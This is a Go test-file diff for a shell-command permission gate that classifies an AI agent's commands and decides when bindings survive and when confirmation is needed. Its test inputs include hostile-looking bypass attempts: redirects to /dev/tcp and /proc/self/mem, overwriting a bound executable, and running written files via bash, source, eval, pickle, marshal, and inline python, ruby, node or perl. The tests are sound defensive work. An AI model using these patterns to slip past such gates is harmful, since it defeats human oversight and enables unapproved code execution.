@@ -117,7 +117,9 @@ func TestLarkLiteralPrefixIndependentReadSafety(t *testing.T) {
 		{"process substitution before assignment", `cat <(printf example); READER=/tmp/reader.sh; $READER list`, 1},
 		{"arithmetic expansion before assignment", `ls $((1 + 1)); READER=/tmp/reader.sh; $READER list`, 1},
 		{"parameter assignment before assignment", `ls ${OTHER:=/tmp}; READER=/tmp/reader.sh; $READER list`, 1},
-		{"file output clears assignment", `READER=/tmp/reader.sh; ls /tmp > /tmp/listing; $READER list`, 1},
+		// A literal file write keeps unrelated bindings (#21575), but not one whose file it may replace.
+		{"literal file output keeps an unrelated assignment", `READER=/tmp/reader.sh; ls /tmp > /tmp/listing; $READER list`, 0},
+		{"file output over the bound file clears assignment", `READER=/tmp/reader.sh; ls /tmp > /tmp/reader.sh; $READER list`, 1},
 		{"dynamic redirect clears assignment", `READER=/tmp/reader.sh; ls /tmp 2>$ERROR_FILE; $READER list`, 1},
 		{"environment assignment clears binding", `READER=/tmp/reader.sh; EXAMPLE=value ls /tmp; $READER list`, 1},
 		{"unsupported wrapper stops resolution", `xargs ls /tmp/*/; READER=/tmp/reader.sh; $READER list`, 1},
@@ -533,6 +535,118 @@ func TestLarkLiteralConcatSubshellPermissionModes(t *testing.T) {
 		{name: "plan mode keeps normal read flow", mode: proto.ModePlan, command: read, want: ""},
 		{name: "inbox default keeps normal read flow", origin: originInbox, mode: proto.ModeDefault, command: read, want: ""},
 		{name: "health keeps normal read flow", mode: proto.ModeBypass, command: read, health: true, want: ""},
+		{name: "ordinary default write confirms", mode: proto.ModeDefault, command: write, want: "deny", cards: 1},
+		{name: "plan mode write confirms", mode: proto.ModePlan, command: write, want: "deny", cards: 1},
+		{name: "inbox write is refused", origin: originInbox, mode: proto.ModeBypass, command: write, want: "deny"},
+		{name: "health write confirms", mode: proto.ModeBypass, command: write, health: true, want: "deny", cards: 1},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			n := codexTestNode(t)
+			fh := withFakeHub(t, n)
+			cwd := t.TempDir()
+			n.larkCfg, n.larkCfgAt = olCfg(), time.Now().Add(time.Hour)
+			n.larkCfg.Gates = []proto.CommandGate{exampleGate("")}
+			n.procs[testThread] = &assistantProc{id: testThread, agent: "claude", origin: tc.origin, cwd: cwd, exited: make(chan struct{})}
+			n.persistModes(testThread, tc.mode, "")
+			if tc.health {
+				n.gates().markSpace(testThread)
+			}
+			fh.answer = func(proto.Interaction) proto.Resolution { no := false; return proto.Resolution{Allow: &no} }
+			decision, reason, err := n.larkCheck(context.Background(), testThread, cwd, tc.command,
+				proto.Interaction{SessionID: testThread, ExpiresAt: time.Now().Add(time.Minute)})
+			if err != nil || decision != tc.want || len(fh.interactions()) != tc.cards {
+				t.Fatalf("decision=%q reason=%q cards=%d err=%v; want %q/%d", decision, reason, len(fh.interactions()), err, tc.want, tc.cards)
+			}
+		})
+	}
+}
+
+// A literal stdout/stderr file redirect changes no shell variable, so a proven command prefix survives it (#21575).
+// Dynamic, relative or special targets, descriptor variables, input and here-documents, and any binding the write
+// may replace keep clearing bindings; writes later executed stay visible to larkTextRuns.
+func TestLarkLiteralFileOutput(t *testing.T) {
+	const bind = "LARK=/opt/example/bin/lark-cli\n"
+	const fetch = `"$LARK" docs +fetch --as user --doc example --doc-format markdown`
+	batch := bind + fetch + " > /tmp/example/one.json\n" + fetch + " > /tmp/example/two.json\n" + fetch + " > /tmp/example/three.json"
+	for _, tc := range []struct {
+		name, command string
+		cards         int
+	}{
+		{"three redirected fetches", batch, 0},
+		{"three redirected fetches and inline JSON parsing", batch + "\npython3 -c 'import json; print(len(json.load(open(\"/tmp/example/one.json\"))))'", 0},
+		{"append and stderr file", bind + fetch + " >> /tmp/example/one.json 2> /tmp/example/err.log; " + fetch, 0},
+		{"stdout file and stderr merge", bind + fetch + " > /tmp/example/one.json 2>&1 && " + fetch, 0},
+		{"both streams to a file", bind + fetch + " &> /tmp/example/one.json; " + fetch + " &>> /tmp/example/one.json", 0},
+		{"quoted literal targets", bind + fetch + ` > "/tmp/example/one.json"; ` + fetch + ` > '/tmp/example/two.json'; ` + fetch, 0},
+		{"echo to a literal file keeps the binding", bind + "echo start > /tmp/example/log.json; " + fetch, 0},
+		{"unrelated literal file keeps a bound directory", "D=/opt/example/bin\necho x > /tmp/example/one.json; \"$D/tool\" --version", 0},
+
+		{"outward write after redirected fetches stays blocked", batch + "\n\"$LARK\" im +messages-send --chat-id oc_example --text hello", 1},
+		{"dynamic target clears the binding", bind + fetch + ` > "$OUT"; ` + fetch, 1},
+		{"command substitution target clears the binding", bind + fetch + " > /tmp/example/$(id -u).json; " + fetch, 1},
+		{"glob target clears the binding", bind + fetch + " > /tmp/example/*.json; " + fetch, 1},
+		{"brace target clears the binding", bind + fetch + " > /tmp/example/{a,b}.json; " + fetch, 1},
+		{"relative target clears the binding", bind + fetch + " > doc.json; " + fetch, 1},
+		{"tilde target clears the binding", bind + fetch + " > ~/doc.json; " + fetch, 1},
+		{"parent reference target clears the binding", bind + fetch + " > /tmp/example/../doc.json; " + fetch, 1},
+		{"double-quoted expansion target clears the binding", bind + fetch + ` > "/tmp/$USER.json"; ` + fetch, 1},
+		{"descriptor variable clears the binding", bind + fetch + " {FD}> /tmp/example/one.json; " + fetch, 1},
+		{"other descriptor clears the binding", bind + fetch + " 3> /tmp/example/one.json; " + fetch, 1},
+		{"clobber operator clears the binding", bind + fetch + " >| /tmp/example/one.json; " + fetch, 1},
+		{"input file clears the binding", bind + "cat < /tmp/example/in.json; " + fetch, 1},
+		{"read-write file clears the binding", bind + "cat <> /tmp/example/in.json; " + fetch, 1},
+		{"here-document clears the binding", bind + "cat <<EOF > /tmp/example/one.json\nhello\nEOF\n" + fetch, 1},
+		{"network device clears the binding", bind + fetch + " > /dev/tcp/example.com/80; " + fetch, 1},
+		{"process memory clears the binding", bind + "echo x > /proc/self/mem; " + fetch, 1},
+		{"overwriting the bound executable drops it", bind + "echo x > /opt/example/bin/lark-cli; " + fetch, 1},
+		{"overwriting a directory above the bound executable drops it", bind + "echo x > /opt/example/bin; " + fetch, 1},
+		{"overwriting below a bound directory drops it", "D=/opt/example/bin\necho x > /opt/example/bin/tool; \"$D/tool\" --version", 1},
+		{"relative bound executable is dropped", "LARK=./bin/lark-cli\necho x > /tmp/example/one.json; " + fetch, 1},
+		{"bare bound name with the same base is dropped", "LARK=lark-cli\necho x > /opt/login/bin/lark-cli; " + fetch, 1},
+		{"redirected fetch run as python stays blocked", bind + fetch + " > /tmp/example/run.py && python3 /tmp/example/run.py", 1},
+		{"redirected fetch run by bash stays blocked", bind + fetch + " > /tmp/example/run.sh; bash /tmp/example/run.sh", 1},
+		{"redirected fetch sourced stays blocked", bind + fetch + " > /tmp/example/run.sh; source /tmp/example/run.sh", 1},
+		{"script naming lark-cli written then run stays blocked", bind + "echo 'lark-cli im +messages-send --text hi' > /tmp/example/x.sh; " + fetch + "; bash /tmp/example/x.sh", 1},
+		{"redirected fetch executed by inline python stays blocked", batch + "\npython3 -c 'exec(open(\"/tmp/example/one.json\").read())'", 1},
+		{"redirected fetch run through inline os.system stays blocked", batch + "\npython3 -c 'import os; os.system(\"sh /tmp/example/one.json\")'", 1},
+		// Inline code that passes selfContainedCode can still load and run a written file.
+		{"redirected fetch loaded by inline pickle stays blocked", batch + "\npython3 -c 'import pickle; pickle.load(open(\"/tmp/example/one.json\",\"rb\"))'", 1},
+		{"redirected fetch loaded by inline marshal stays blocked", batch + "\npython3 -c 'import marshal; marshal.load(open(\"/tmp/example/one.json\",\"rb\"))'", 1},
+		{"redirected fetch required by inline ruby stays blocked", batch + "\nruby -e 'require \"/tmp/example/one.json\"'", 1},
+		{"redirected fetch loaded by inline lua stays blocked", batch + "\nlua -e 'dofile(\"/tmp/example/one.json\")'", 1},
+		{"redirected fetch required by inline node stays blocked", batch + "\nnode -e 'require(\"/tmp/example/one.json\")'", 1},
+		{"redirected fetch run by inline perl do stays blocked", batch + "\nperl -e 'do \"/tmp/example/one.json\"'", 1},
+		// The shell fills in inline code from a variable or a command at run time: the words show none of it.
+		{"script written then inline python from a variable stays blocked", "echo 'lark-cli im +messages-send --text hi' > /tmp/example/x.sh; python3 -c \"$CODE\"", 1},
+		{"script written then inline python from a braced variable stays blocked", "echo 'lark-cli im +messages-send --text hi' > /tmp/example/x.sh; python3 -c \"import json; ${CODE}\"", 1},
+		{"script written then inline python from a command stays blocked", "echo 'lark-cli im +messages-send --text hi' > /tmp/example/x.sh; python3 -c \"$(cat /tmp/example/payload)\"", 1},
+		{"script written then inline python from backquotes stays blocked", "echo 'lark-cli im +messages-send --text hi' > /tmp/example/x.sh; python3 -c \"`cat /tmp/example/payload`\"", 1},
+		{"redirected fetch then inline python from a variable stays blocked", batch + "\npython3 -c \"$CODE\"", 1},
+		{"redirected fetch then inline python from a command stays blocked", batch + "\npython3 -c \"$(cat /tmp/example/payload)\"", 1},
+		{"eval with a literal redirect stays blocked", bind + `eval "$PAYLOAD" > /tmp/example/one.json; ` + fetch, 1},
+		{"rm with a literal redirect still clears the binding", bind + "rm -f /tmp/example/a > /tmp/example/out.json; " + fetch, 1},
+		{"assignment with a literal redirect stays blocked", bind + "X=1 > /tmp/example/one.json; " + fetch, 1},
+		{"prefixed environment with a literal redirect clears the binding", bind + "FOO=1 echo x > /tmp/example/one.json; " + fetch, 1},
+	} {
+		t.Run(tc.name, func(t *testing.T) { assertAssistantBypassClassification(t, tc.command, tc.cards) })
+	}
+}
+
+func TestLarkLiteralFileOutputPermissionModes(t *testing.T) {
+	const read = "REQUEST=/tmp/example/scripts/ex.sh\n$REQUEST GET /health > /tmp/example/health.json; $REQUEST GET /health"
+	const write = "REQUEST=/tmp/example/scripts/ex.sh\n$REQUEST GET /health > /tmp/example/health.json; $REQUEST POST /messages/example/recall"
+	t.Run("bypass read", func(t *testing.T) { assertAssistantBypassClassification(t, read, 0, exampleGate("")) })
+	t.Run("bypass write", func(t *testing.T) { assertAssistantBypassClassification(t, write, 1, exampleGate("")) })
+	for _, tc := range []struct {
+		name, origin, mode, command, want string
+		health                            bool
+		cards                             int
+	}{
+		// Every gated call is resolved and classified, so the ordinary read flow allows them.
+		{name: "ordinary default allows classified reads", mode: proto.ModeDefault, command: read, want: "allow"},
+		{name: "plan mode allows classified reads", mode: proto.ModePlan, command: read, want: "allow"},
+		{name: "inbox default allows classified reads", origin: originInbox, mode: proto.ModeDefault, command: read, want: "allow"},
+		{name: "health allows classified reads", mode: proto.ModeBypass, command: read, health: true, want: "allow"},
 		{name: "ordinary default write confirms", mode: proto.ModeDefault, command: write, want: "deny", cards: 1},
 		{name: "plan mode write confirms", mode: proto.ModePlan, command: write, want: "deny", cards: 1},
 		{name: "inbox write is refused", origin: originInbox, mode: proto.ModeBypass, command: write, want: "deny"},
